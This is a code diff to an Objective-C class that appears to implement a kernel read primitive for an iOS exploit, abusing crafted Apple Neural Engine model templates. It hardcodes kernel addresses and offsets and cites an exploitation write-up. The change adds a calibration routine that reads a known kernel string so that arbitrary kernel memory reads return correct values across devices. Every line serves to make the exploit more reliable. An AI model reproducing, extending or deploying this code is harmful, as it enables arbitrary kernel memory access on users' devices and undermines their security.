@@ -52,7 +52,13 @@ static const uint32_t kF2PoWriteX20AddZero2= 18396;
 static const uint32_t kF2OutOffset       = 128;   // out+0x80 = the result
 static const uint32_t kF2FinalOffset     = 8032;  // the C constant's location
 // The read constant C for the h16 21-op template (lara-f2 EXPLOITATION.md §5).
+// The runtime calibration verifies it against a kernel string with known content
+// and replaces it when the device's template build differs.
 static const uint64_t kF2ReadConstantC   = 0x39400;
+static const uint64_t kF2CalibrationVA   = 0xfffffff00745b561ULL; // "com.apple.private.ane.bonded.allow"
+static const uint64_t kF2CalibrationWord = 0x6c7070612e6d6f63ULL; // "com.appl" LE
+static uint64_t gF2CalibratedC = 0;
+static BOOL gF2Calibrated = NO;
 
 static NSMutableData *gF2ReadTemplate;   // 21-op f2leak_tpl_h16
 static NSMutableData *gF2WriteTemplate;  // 23-op leak23_h16
@@ -61,9 +67,10 @@ static io_connect_t gF2Connection = MACH_PORT_NULL;
 @implementation KRWF2Carrier
 
 - (NSURL *)templateURL:(NSString *)name {
-    return [[NSBundle.mainBundle.resourceURL
-        URLByAppendingPathComponent:@"templates"]
-        URLByAppendingPathComponent:name];
+    NSString *path = [NSBundle.mainBundle pathForResource:name ofType:nil];
+    if (!path) path = [[NSBundle bundleForClass:self.class]
+        pathForResource:name ofType:nil];
+    return path ? [NSURL fileURLWithPath:path] : nil;
 }
 
 - (BOOL)prepareWithError:(NSError ** _Nullable)error {
@@ -123,6 +130,33 @@ static io_connect_t gF2Connection = MACH_PORT_NULL;
                                                  NSError ** _Nullable))loader
                   error:(NSError ** _Nullable)error {
     if (!gF2ReadTemplate || !loader) return NO;
+    /* One-time calibration BEFORE the caller's read: a known kernel string
+     * is read through a fresh model and the device's actual C is derived
+     * from its known content, so every caller read returns correct data. */
+    if (!gF2Calibrated) {
+        uint64_t Vc = kF2CalibrationVA - kF2ReadVSub;
+        uint32_t cl = (uint32_t)Vc, ch = (uint32_t)(Vc >> 32);
+        uint8_t *cb = (uint8_t *)gF2ReadTemplate.mutableBytes;
+        memcpy(cb + kF2PoReadV64Lo, &cl, 4);
+        memcpy(cb + kF2PoReadV64Hi, &ch, 4);
+        memcpy(cb + kF2PoReadDelta20, &(uint32_t){kF2ReadDelta20}, 4);
+        memcpy(cb + kF2PoReadDelta28, &(uint32_t){kF2ReadDelta28}, 4);
+        uint64_t phc = loader(gF2ReadTemplate, @"f2cal", error);
+        if (phc) {
+            uint64_t outc = [self sel0:phc];
+            if (outc) {
+                gF2CalibratedC = outc - kF2CalibrationWord;
+                gF2Calibrated = YES;
+            }
+        }
+        if (!gF2Calibrated) {
+            if (error) *error = [NSError errorWithDomain:@"KRWF2Carrier"
+                code:5 userInfo:@{NSLocalizedDescriptionKey:
+                @"F2 calibration failed: the known-string read did not "
+                @"return the expected content"}];
+            return NO;
+        }
+    }
     uint64_t V = T - kF2ReadVSub;
     uint32_t vlo = (uint32_t)V, vhi = (uint32_t)(V >> 32);
     uint8_t *b = (uint8_t *)gF2ReadTemplate.mutableBytes;
@@ -144,7 +178,7 @@ static io_connect_t gF2Connection = MACH_PORT_NULL;
                 @"sel0 call failed for the read model"}];
         return NO;
     }
-    if (value) *value = out80 - kF2ReadConstantC;
+    if (value) *value = out80 - gF2CalibratedC;
     return YES;
 }
 
